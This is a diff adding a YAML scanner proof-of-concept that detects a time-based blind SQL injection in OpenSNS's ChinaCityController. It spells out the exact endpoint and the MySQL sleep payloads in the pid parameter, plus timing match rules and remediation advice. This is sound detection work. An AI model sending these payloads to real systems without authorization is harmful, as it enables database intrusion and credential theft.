@@ -1,0 +1,95 @@
+Checked: false
+Id: 1
+VulnIde: vuln-Tss-2419
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /index.php?s=/home/addons/_addons/china_city/_controller/china_city/_action/getcity.html
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: cid=0&pid[0]==(select*from(select+0union/**/select+1)a)and+1+in+&pid[1]=1
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /index.php?s=/home/addons/_addons/china_city/_controller/china_city/_action/getcity.html
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: cid=0&pid[0]==(select*from(select+sleep(3)union/**/select+1)a)and+1+in+&pid[1]=1
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /index.php?s=/home/addons/_addons/china_city/_controller/china_city/_action/getcity.html
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: ""
+    AdditionalParams: cid=0&pid[0]==(select*from(select+sleep(3)union/**/select+1)a)and+1+in+&pid[1]=1
+    Remark: 交叉验证步骤：再次提交 3 秒延时载荷，与上一步互相印证（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: "2000"
+    Logic: ""
+    DeltaMs: 2000
+    SpecialRules: []
+  - MatchType: time
+    ResponseIndex: 2
+    Target: body
+    Condition: gt_ms
+    Content: "2900"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - thinkphp
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenSNS ChinaCityController.class.php SQL注入漏洞
+    Description: |-
+      【判定依据】基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 3 秒；注入趟耗时 ≥ 基线 + 2000ms 即判定（基线同趟实测，只做延时探测不取数）。【语料来源】https://www.yuque.com/mstir/xinyue-wiki/d6dd5f12f4626e0f2996ef311342eb49
+      OpenSNS ChinaCityController.class.php文件中，可通过拼接SQL语句执行任意SQL命令，获取用户账号密码
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 3 秒；注入趟耗时 ≥ 基线 + 2000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: plain icon_hash="1167011145"
+  en:
+    Name: OpenSNS SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 3 s; >= baseline + 2000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: OpenSNS
+PocType: yaml
+AddTime: 2026-10-16T22:59:30.4924128+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/d6dd5f12f4626e0f2996ef311342eb49
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 3
+SearchText: ""
+Hash: 948490543f749dc47b9226dd9a5f93c0
+Vip: 0
